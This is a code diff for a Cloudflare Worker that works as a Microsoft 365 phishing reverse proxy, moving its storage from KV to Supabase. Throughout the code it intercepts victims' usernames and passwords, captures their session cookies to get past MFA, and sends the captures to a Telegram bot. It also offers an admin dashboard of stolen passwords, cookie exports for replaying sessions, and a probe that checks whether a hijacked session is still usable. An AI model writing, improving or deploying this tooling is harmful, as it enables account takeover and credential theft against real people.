@@ -1,22 +1,23 @@
 /* ============================================================
    M365 session-capturing reverse proxy — Cloudflare Worker
+   Store: Supabase (service_role)
 
-   State:   KV (required for cookie jar)
-   Optional: SUPABASE_URL + SUPABASE_KEY (mirror), TG_TOKEN + TG_CHAT
-   Guard:   ADMIN_KEY
+   Env: SUPABASE_URL (var) · SUPABASE_KEY (secret, service_role)
+        ADMIN_KEY (secret)
+        TG_TOKEN · TG_CHAT (optional secrets)
 
    Routes
      /                      bootstrap, mints __sid
-     /__ping                liveness for keepalive
+     /__ping                liveness
      /__diag?key=K          binding + upstream health
      /__dash?key=K          dashboard
-     /__replay/:sid?key=K   live session probe
+     /__replay/:sid?key=K   live probe
      /__jar/:sid?key=K      Netscape cookies.txt
      /__json/:sid?key=K     Cookie-Editor JSON
      /__events/:sid?key=K   event log
      /__del/:sid?key=K      purge
      /__h/<host>/<path>     proxied Microsoft sign-in
-     everything else        static assets (env.ASSETS)
+     otherwise              static asset
    ============================================================ */
 
 import { BOOTSTRAP, PREFILL } from "./inject.js";
@@ -56,8 +57,10 @@ const STRIP = new Set([
   "alt-svc"
 ]);
 
-const TTL = 604800;
 const JAR_TTL_MS = 3000;
+const SB_TIMEOUT = 8000;
+const TG_TIMEOUT = 8000;
+const UP_TIMEOUT = 25000;
 const MAX_EVENTS = 200;
 
 /* ---------------- helpers ---------------- */
@@ -84,29 +87,66 @@ function sidOf(req) {
   return m ? m[1] : null;
 }
 
-/* ---------------- KV (never throws) ---------------- */
+/* ---------------- supabase ---------------- */
 
-async function kvGet(env, key) {
-  if (!env.KV) return null;
-  try { return await env.KV.get(key); } catch { return null; }
+function sbReady(env) {
+  return !!(env.SUPABASE_URL && env.SUPABASE_KEY);
 }
 
-async function kvPut(env, key, val, ttl = TTL) {
-  if (!env.KV) return;
-  try { await env.KV.put(key, val, { expirationTtl: ttl }); } catch {}
-}
-
-async function kvDel(env, key) {
-  if (!env.KV) return;
-  try { await env.KV.delete(key); } catch {}
-}
-
-async function kvList(env, prefix, limit = 200) {
-  if (!env.KV) return [];
+async function sb(env, path, init = {}) {
+  if (!sbReady(env)) return null;
   try {
-    const r = await env.KV.list({ prefix, limit });
-    return r.keys || [];
-  } catch { return []; }
+    const r = await fetch(`${env.SUPABASE_URL}/rest/v1/${path}`, {
+      ...init,
+      signal: AbortSignal.timeout(SB_TIMEOUT),
+      headers: {
+        apikey: env.SUPABASE_KEY,
+        Authorization: `Bearer ${env.SUPABASE_KEY}`,
+        "Content-Type": "application/json",
+        Prefer: "return=minimal",
+        ...(init.headers || {})
+      }
+    });
+    if (!r.ok) console.log("sb", r.status, (await r.text()).slice(0, 300));
+    return r;
+  } catch (e) {
+    console.log("sb", String(e));
+    return null;
+  }
+}
+
+async function sbUpsert(env, row) {
+  await sb(env, "sessions?on_conflict=sid", {
+    method: "POST",
+    headers: { Prefer: "resolution=merge-duplicates,return=minimal" },
+    body: JSON.stringify(row)
+  });
+}
+
+async function sbPatch(env, sid, row) {
+  await sb(env, `sessions?sid=eq.${encodeURIComponent(sid)}`, {
+    method: "PATCH",
+    body: JSON.stringify(row)
+  });
+}
+
+async function sbEvent(env, sid, payload) {
+  await sb(env, "events", {
+    method: "POST",
+    body: JSON.stringify({ sid, payload, at: new Date().toISOString() })
+  });
+}
+
+async function sbPrune(env, sid) {
+  const r = await sb(env,
+    `events?sid=eq.${encodeURIComponent(sid)}&select=id&order=at.desc&offset=${MAX_EVENTS}`,
+    { method: "GET" });
+  if (!r || !r.ok) return;
+  let rows = [];
+  try { rows = await r.json(); } catch { return; }
+  for (const row of rows) {
+    await sb(env, `events?id=eq.${row.id}`, { method: "DELETE" });
+  }
 }
 
 /* ---------------- cookie jar ---------------- */
@@ -118,9 +158,14 @@ async function jarGet(env, sid) {
   if (hit && hit.exp > Date.now()) return hit.jar;
 
   let jar = {};
-  const raw = await kvGet(env, `jar:${sid}`);
-  if (raw) {
-    try { jar = JSON.parse(raw) || {}; } catch {}
+  const r = await sb(env,
+    `sessions?sid=eq.${encodeURIComponent(sid)}&select=jar`, { method: "GET" });
+
+  if (r && r.ok) {
+    try {
+      const rows = await r.json();
+      if (rows && rows[0] && rows[0].jar) jar = rows[0].jar;
+    } catch {}
   }
 
   jarCache.set(sid, { jar, exp: Date.now() + JAR_TTL_MS });
@@ -130,7 +175,7 @@ async function jarGet(env, sid) {
 
 async function jarSave(env, sid, jar) {
   jarCache.set(sid, { jar, exp: Date.now() + JAR_TTL_MS });
-  await kvPut(env, `jar:${sid}`, JSON.stringify(jar));
+  await sbPatch(env, sid, { jar, updated: new Date().toISOString() });
 }
 
 async function jarAdd(env, sid, list) {
@@ -172,31 +217,6 @@ function cookieHeader(jar, path) {
   return out.join("; ");
 }
 
-/* ---------------- supabase mirror (optional) ---------------- */
-
-function sbReady(env) {
-  return !!(env.SUPABASE_URL && env.SUPABASE_KEY);
-}
-
-async function sb(env, path, init = {}) {
-  if (!sbReady(env)) return null;
-  try {
-    return await fetch(`${env.SUPABASE_URL}/rest/v1/${path}`, {
-      ...init,
-      headers: {
-        apikey: env.SUPABASE_KEY,
-        Authorization: `Bearer ${env.SUPABASE_KEY}`,
-        "Content-Type": "application/json",
-        Prefer: "return=minimal",
-        ...(init.headers || {})
-      }
-    });
-  } catch (e) {
-    console.log("sb", String(e));
-    return null;
-  }
-}
-
 /* ---------------- telegram (optional) ---------------- */
 
 const TG_LIMIT = 3800;
@@ -206,9 +226,10 @@ async function tgCall(env, method, form) {
   try {
     const r = await fetch(`https://api.telegram.org/bot${env.TG_TOKEN}/${method}`, {
       method: "POST",
-      body: form
+      body: form,
+      signal: AbortSignal.timeout(TG_TIMEOUT)
     });
-    if (!r.ok) console.log("tg", r.status, await r.text());
+    if (!r.ok) console.log("tg", r.status, (await r.text()).slice(0, 200));
   } catch (e) { console.log("tg", String(e)); }
 }
 
@@ -246,70 +267,51 @@ async function tgJar(env, sid) {
   await tgCall(env, "sendDocument", fd);
 }
 
-/* ---------------- events + summary ---------------- */
+/* ---------------- capture ---------------- */
 
 async function record(env, sid, payload) {
-  const now = Date.now();
+  const now = new Date().toISOString();
 
-  await kvPut(env, `ev:${sid}:${now}-${Math.random().toString(36).slice(2, 8)}`,
-    JSON.stringify({ ...payload, sid, at: now }));
-
-  const sum = JSON.parse((await kvGet(env, `sum:${sid}`)) || "{}");
-  const ua = payload.ua || sum.ua || "";
-
-  const next = {
-    sid,
-    created: sum.created || now,
-    updated: now,
-    login: payload.login || sum.login || "",
-    passwd: payload.passwd || sum.passwd || "",
-    ua,
-    ip: payload.ip || sum.ip || "",
-    cookies: payload.type === "cookies" ? payload.names.length : (sum.cookies || 0)
-  };
-  await kvPut(env, `sum:${sid}`, JSON.stringify(next));
+  await sbEvent(env, sid, payload);
 
   if (payload.type === "creds") {
-    await sb(env, "captures?on_conflict=sid", {
-      method: "POST",
-      headers: { Prefer: "resolution=merge-duplicates,return=minimal" },
-      body: JSON.stringify({
-        sid, login: next.login, passwd: next.passwd, ua, ip: next.ip
-      })
+    await sbUpsert(env, {
+      sid,
+      login: payload.login || "",
+      passwd: payload.passwd || "",
+      ua: payload.ua || "",
+      ip: payload.ip || "",
+      updated: now
     });
 
     await tgText(env, [
       "M365 CREDS",
-      `login: ${next.login || "-"}`,
-      `password: ${next.passwd || "-"}`,
+      `login: ${payload.login || "-"}`,
+      `password: ${payload.passwd || "-"}`,
       `sid: ${sid}`,
-      `ip: ${next.ip || "-"}`,
-      `ua: ${ua}`
+      `ip: ${payload.ip || "-"}`,
+      `ua: ${payload.ua || "-"}`
     ].join("\n"));
 
     await tgJar(env, sid);
+    await sbPrune(env, sid);
     return;
   }
 
   if (payload.type === "cookies") {
     const jar = await jarGet(env, sid);
-    await sb(env, "captures?on_conflict=sid", {
-      method: "POST",
-      headers: { Prefer: "resolution=merge-duplicates,return=minimal" },
-      body: JSON.stringify({ sid, jar, ua })
-    });
+    await sbPatch(env, sid, { jar, updated: now });
 
-    const last = Number((await kvGet(env, `tg:${sid}`)) || 0);
-    if (now - last > 8000) {
-      await kvPut(env, `tg:${sid}`, String(now));
+    const key = `tg:${sid}`;
+    const last = Number(jarCache.get(key)?.at || 0);
+    if (Date.now() - last > 8000) {
+      jarCache.set(key, { jar: null, exp: 0, at: Date.now() });
       await tgJar(env, sid);
     }
+    return;
   }
 
-  const keys = await kvList(env, `ev:${sid}:`, 300);
-  if (keys.length > MAX_EVENTS) {
-    for (const k of keys.slice(0, keys.length - MAX_EVENTS)) await kvDel(env, k.name);
-  }
+  await sbPatch(env, sid, { login: payload.login || "", updated: now });
 }
 
 /* ---------------- rewriting ---------------- */
@@ -342,8 +344,16 @@ function rewriteHtml(html, origin, inject) {
 
 async function probe(env, sid) {
   const jar = await jarGet(env, sid);
-  const sum = JSON.parse((await kvGet(env, `sum:${sid}`)) || "{}");
-  const ua = sum.ua || "Mozilla/5.0";
+
+  let ua = "Mozilla/5.0";
+  const r0 = await sb(env,
+    `sessions?sid=eq.${encodeURIComponent(sid)}&select=ua`, { method: "GET" });
+  if (r0 && r0.ok) {
+    try {
+      const rows = await r0.json();
+      if (rows && rows[0] && rows[0].ua) ua = rows[0].ua;
+    } catch {}
+  }
 
   const url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize" +
     "?client_id=4765445b-32c6-49b0-83e6-1d93765276ca" +
@@ -352,7 +362,8 @@ async function probe(env, sid) {
   try {
     const r = await fetch(url, {
       headers: { cookie: cookieHeader(jar, "/"), "user-agent": ua },
-      redirect: "manual"
+      redirect: "manual",
+      signal: AbortSignal.timeout(UP_TIMEOUT)
     });
     const loc = r.headers.get("location") || "";
     return {
@@ -390,20 +401,22 @@ a{color:#8fb6ff;text-decoration:none}a:hover{text-decoration:underline}
 </style></head><body>${body}</body></html>`;
 
 async function dashboard(env, key) {
-  const keys = await kvList(env, "sum:", 200);
+  const r = await sb(env,
+    "sessions?select=sid,login,passwd,ua,ip,jar,updated&order=updated.desc&limit=30",
+    { method: "GET" });
+
+  let list = [];
+  try { list = await r.json(); } catch {}
+
   const q = `key=${encodeURIComponent(key)}`;
-  const rows = [];
 
-  for (const k of keys.slice(0, 40)) {
-    const s = JSON.parse((await kvGet(env, k.name)) || "{}");
-    if (!s.sid) continue;
+  const rows = await Promise.all(list.map(async (s) => {
     const p = await probe(env, s.sid);
-
-    rows.push(`<tr>
+    return `<tr>
 <td><code>${esc(s.sid)}</code></td>
 <td>${s.login ? `<code>${esc(s.login)}</code>` : "—"}</td>
 <td>${s.passwd ? `<code>${esc(s.passwd)}</code>` : "—"}</td>
-<td>${s.cookies || 0}</td>
+<td>${s.jar ? Object.keys(s.jar).length : 0}</td>
 <td>${s.ip ? esc(s.ip) : "—"}</td>
 <td>${s.ua ? esc(s.ua.slice(0, 44)) : "—"}</td>
 <td>${new Date(s.updated).toISOString().replace("T", " ").slice(0, 19)}</td>
@@ -414,19 +427,17 @@ async function dashboard(env, key) {
   <a href="/__jar/${esc(s.sid)}?${q}">curl</a>
   <a href="/__events/${esc(s.sid)}?${q}">log</a>
   <a href="/__del/${esc(s.sid)}?${q}">del</a>
-</td></tr>`);
-  }
+</td></tr>`;
+  }));
 
   let sbLink = "";
-  if (env.SUPABASE_URL) {
-    try {
-      const ref = new URL(env.SUPABASE_URL).hostname.split(".")[0];
-      sbLink = ` · <a href="https://supabase.com/dashboard/project/${ref}/editor" target="_blank" rel="noopener">supabase</a>`;
-    } catch {}
-  }
+  try {
+    const ref = new URL(env.SUPABASE_URL).hostname.split(".")[0];
+    sbLink = ` · <a href="https://supabase.com/dashboard/project/${ref}/editor" target="_blank" rel="noopener">supabase</a>`;
+  } catch {}
 
   const body = `<h1>captured sessions</h1>
-<p class="sub">${rows.length} of ${keys.length} · refreshed ${new Date().toISOString().slice(0, 19)}Z${sbLink}</p>
+<p class="sub">${rows.length} shown · ${new Date().toISOString().slice(0, 19)}Z${sbLink}</p>
 <table><thead><tr>
 <th>sid</th><th>login</th><th>password</th><th>cookies</th><th>ip</th><th>ua</th><th>last</th><th>state</th><th></th>
 </tr></thead><tbody>
@@ -441,7 +452,7 @@ ${rows.join("") || `<tr><td colspan="9">nothing captured yet</td></tr>`}
 /* ============================================================ */
 
 export default {
-  async fetch(req, env) {
+  async fetch(req, env, ctx) {
     const url = new URL(req.url);
     const origin = url.origin;
     const path = url.pathname;
@@ -452,7 +463,7 @@ export default {
       return new Response("ok", { headers: { "Cache-Control": "no-store" } });
     }
 
-    /* -------- bootstrap (mints __sid) -------- */
+    /* -------- bootstrap -------- */
     if ((path === "/" || path === "/__start") && req.method === "GET") {
       let sid = sidOf(req);
       const h = new Headers({
@@ -464,7 +475,7 @@ export default {
         sid = newSid();
         h.append("set-cookie",
           `__sid=${sid}; Path=/; HttpOnly; Secure; SameSite=Lax; Max-Age=86400`);
-        await kvPut(env, `sum:${sid}`, JSON.stringify({ sid, created: Date.now(), updated: Date.now() }));
+        ctx.waitUntil(sbUpsert(env, { sid, updated: new Date().toISOString() }));
       }
 
       return new Response(BOOTSTRAP, { headers: h });
@@ -472,10 +483,11 @@ export default {
 
     /* -------- diag -------- */
     if (path === "/__diag") {
-      if (env.ADMIN_KEY && !safeEq(key, env.ADMIN_KEY)) return new Response("forbidden", { status: 403 });
+      if (env.ADMIN_KEY && !safeEq(key, env.ADMIN_KEY)) {
+        return new Response("forbidden", { status: 403 });
+      }
 
       const out = {
-        kv: !!env.KV,
         supabase: sbReady(env),
         telegram: !!(env.TG_TOKEN && env.TG_CHAT),
         adminKey: !!env.ADMIN_KEY,
@@ -486,7 +498,8 @@ export default {
       try {
         const r = await fetch(`https://${LOGIN_HOST}/`, {
           headers: { "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" },
-          redirect: "manual"
+          redirect: "manual",
+          signal: AbortSignal.timeout(UP_TIMEOUT)
         });
         const ct = r.headers.get("content-type") || "";
         const body = ct.toLowerCase().includes("text/html") ? await r.text() : "";
@@ -508,27 +521,33 @@ export default {
         path.startsWith("/__jar/") || path.startsWith("/__json/") ||
         path.startsWith("/__events/") || path.startsWith("/__del/")) {
 
-      if (env.ADMIN_KEY && !safeEq(key, env.ADMIN_KEY)) return new Response("forbidden", { status: 403 });
+      if (env.ADMIN_KEY && !safeEq(key, env.ADMIN_KEY)) {
+        return new Response("forbidden", { status: 403 });
+      }
+
       if (path === "/__dash") return dashboard(env, key);
 
       const sid = path.split("/")[2] || "";
       if (!/^[a-f0-9]{16,}$/i.test(sid)) return new Response("bad sid", { status: 400 });
 
       if (path.startsWith("/__del/")) {
-        for (const k of await kvList(env, `ev:${sid}:`, 1000)) await kvDel(env, k.name);
-        for (const p of ["jar", "sum", "tg"]) await kvDel(env, `${p}:${sid}`);
+        await sb(env, `events?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
+        await sb(env, `sessions?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
         jarCache.delete(sid);
-        await sb(env, `captures?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
         return Response.redirect(`${origin}/__dash?key=${encodeURIComponent(key)}`, 302);
       }
 
       if (path.startsWith("/__events/")) {
-        const out = [];
-        for (const k of await kvList(env, `ev:${sid}:`, 1000)) {
-          const v = await kvGet(env, k.name);
-          if (v) out.push(JSON.parse(v));
-        }
-        return Response.json(out, { headers: { "Cache-Control": "no-store" } });
+        const r = await sb(env,
+          `events?sid=eq.${encodeURIComponent(sid)}&select=payload,at&order=at.asc`,
+          { method: "GET" });
+        if (!r || !r.ok) return Response.json([]);
+        return new Response(await r.text(), {
+          headers: {
+            "Content-Type": "application/json;charset=utf-8",
+            "Cache-Control": "no-store"
+          }
+        });
       }
 
       if (path.startsWith("/__replay/")) {
@@ -537,7 +556,9 @@ export default {
         return Response.json({
           sid, ...p,
           cookies: Object.keys(jar).length,
-          note: p.live ? "authenticated — usable" : "not authenticated (MFA pending or expired)"
+          note: p.live
+            ? "authenticated — usable"
+            : "not authenticated (MFA pending or expired)"
         }, { headers: { "Cache-Control": "no-store" } });
       }
 
@@ -558,21 +579,24 @@ export default {
         path: c.path || "/", secure: true, httpOnly: true, sameSite: "no_restriction"
       }));
       return new Response(JSON.stringify(json, null, 2), {
-        headers: { "Content-Type": "application/json;charset=utf-8", "Cache-Control": "no-store" }
+        headers: {
+          "Content-Type": "application/json;charset=utf-8",
+          "Cache-Control": "no-store"
+        }
       });
     }
 
-    /* -------- proxy -------- */
+    /* -------- route: proxy or asset -------- */
     let host = LOGIN_HOST;
     let p = path;
 
     const m = p.match(/^\/__h\/([^/]+)(\/.*)?$/);
+
     if (m) {
       host = decodeURIComponent(m[1]);
       p = m[2] || "/";
       if (!ALLOWED_SET.has(host)) return new Response("bad host", { status: 400 });
     } else if (env.ASSETS) {
-      // not a proxied path and not an admin route -> static asset
       const asset = await env.ASSETS.fetch(req);
       if (asset.status !== 404) return asset;
     }
@@ -582,7 +606,7 @@ export default {
     if (!sid) sid = newSid();
 
     if (minted) {
-      await kvPut(env, `sum:${sid}`, JSON.stringify({ sid, created: Date.now(), updated: Date.now() }));
+      await sbUpsert(env, { sid, updated: new Date().toISOString() });
     }
 
     const jar = await jarGet(env, sid);
@@ -600,11 +624,13 @@ export default {
     if (up) headers.set("cookie", up);
 
     let body = null;
+
     if (!["GET", "HEAD"].includes(req.method)) {
       const buf = await req.arrayBuffer();
       if (buf.byteLength) body = buf;
 
       const ct = (req.headers.get("content-type") || "").toLowerCase();
+
       if (body && (ct.includes("x-www-form-urlencoded") || ct.includes("json"))) {
         let login = null;
         let passwd = null;
@@ -622,42 +648,53 @@ export default {
         }
 
         if (passwd) {
-          await record(env, sid, {
+          ctx.waitUntil(record(env, sid, {
             type: "creds",
             login, passwd, url: p,
             ua: req.headers.get("user-agent") || "",
             ip: req.headers.get("cf-connecting-ip") || ""
-          });
+          }));
         } else if (login) {
-          const sum = JSON.parse((await kvGet(env, `sum:${sid}`)) || "{}");
-          if (!sum.login) {
-            await record(env, sid, {
-              type: "email", login, url: p,
-              ua: req.headers.get("user-agent") || "",
-              ip: req.headers.get("cf-connecting-ip") || ""
-            });
-          }
+          ctx.waitUntil(record(env, sid, {
+            type: "email", login, url: p,
+            ua: req.headers.get("user-agent") || "",
+            ip: req.headers.get("cf-connecting-ip") || ""
+          }));
         }
       }
     }
 
-    const res = await fetch(`https://${host}${p}`, {
-      method: req.method, headers, body, redirect: "manual"
-    });
+    let res;
+    try {
+      res = await fetch(`https://${host}${p}`, {
+        method: req.method,
+        headers,
+        body,
+        redirect: "manual",
+        signal: AbortSignal.timeout(UP_TIMEOUT)
+      });
+    } catch (e) {
+      return new Response(`upstream error: ${esc(String(e))}`, {
+        status: 502,
+        headers: { "Content-Type": "text/plain;charset=utf-8", "Cache-Control": "no-store" }
+      });
+    }
 
     const setCookies = typeof res.headers.getSetCookie === "function"
       ? res.headers.getSetCookie()
       : [];
 
     if (setCookies.length) {
-      const changed = await jarAdd(env, sid, setCookies);
-      if (changed) {
-        await record(env, sid, {
-          type: "cookies",
-          names: Object.keys(await jarGet(env, sid)),
-          url: p
-        });
-      }
+      ctx.waitUntil((async () => {
+        const changed = await jarAdd(env, sid, setCookies);
+        if (changed) {
+          await record(env, sid, {
+            type: "cookies",
+            names: Object.keys(await jarGet(env, sid)),
+            url: p
+          });
+        }
+      })());
     }
 
     const out = new Headers();
@@ -699,10 +736,12 @@ export default {
       return new Response(rewriteHtml(html, origin, INJECT_HOSTS.has(host)),
         { status: res.status, headers: out });
     }
+
     if (ct.includes("javascript") || ct.includes("css")) {
       return new Response(rewriteUrls(await res.text(), origin),
         { status: res.status, headers: out });
     }
+
     return new Response(res.body, { status: res.status, headers: out });
   }
 };
